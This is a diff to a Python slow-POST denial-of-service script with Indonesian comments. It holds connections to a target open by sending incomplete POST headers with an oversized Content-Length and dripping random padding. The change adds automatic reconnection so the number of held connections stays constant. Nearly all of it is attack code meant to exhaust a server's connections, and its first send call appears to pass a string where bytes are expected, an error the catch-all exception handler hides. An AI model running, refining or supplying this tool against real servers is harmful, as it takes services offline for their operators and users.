@@ -39,29 +39,32 @@ lock = threading.Lock()
 
 def worker(idx):
     global alive
-    try:
-        raw = socket.create_connection((host, port), timeout=10)
-        s = ctx.wrap_socket(raw, server_hostname=host)
-        s.settimeout(30)
-        # header POST belum lengkap -> server nunggu, koneksi ditahan
-        s.sendall(
-            f'POST {path} HTTP/1.1\r\n'
-            f'Host: {host}\r\n'
-            f'User-Agent: Mozilla/5.0 (X11; Linux x86_64)\r\n'
-            f'Content-Type: application/x-www-form-urlencoded\r\n'
-            f'Content-Length: 99999999\r\n'
-        )
-        with lock:
-            alive += 1
-        # drip: kirim header acak + body dikit tiap beberapa detik, gak pernah selesai
-        n = 0
-        while time.time() < stop_at:
-            time.sleep(random.uniform(3, 8))
-            s.sendall(f'X-Pad-{n}: {"a" * random.randint(40, 200)}\r\n'.encode())
-            s.sendall(b'x' * random.randint(16, 256))
-            n += 1
-    except Exception:
-        pass
+    n = 0
+    while time.time() < stop_at:
+        try:
+            raw = socket.create_connection((host, port), timeout=10)
+            s = ctx.wrap_socket(raw, server_hostname=host)
+            s.settimeout(30)
+            # header POST belum lengkap -> server nunggu, koneksi ditahan
+            s.sendall(
+                f'POST {path} HTTP/1.1\r\n'
+                f'Host: {host}\r\n'
+                f'User-Agent: Mozilla/5.0 (X11; Linux x86_64)\r\n'
+                f'Content-Type: application/x-www-form-urlencoded\r\n'
+                f'Content-Length: 99999999\r\n'
+            )
+            with lock:
+                alive += 1
+            # drip: kirim header acak + body dikit tiap beberapa detik, gak pernah selesai
+            n = 0
+            while time.time() < stop_at:
+                time.sleep(random.uniform(3, 8))
+                s.sendall(f'X-Pad-{n}: {"a" * random.randint(40, 200)}\r\n'.encode())
+                s.sendall(b'x' * random.randint(16, 256))
+                n += 1
+        except Exception:
+            pass
+        # koneksi diputus server -> reconnect langsung, maintain jumlah conns
 
 threads = []
 for i in range(conns):
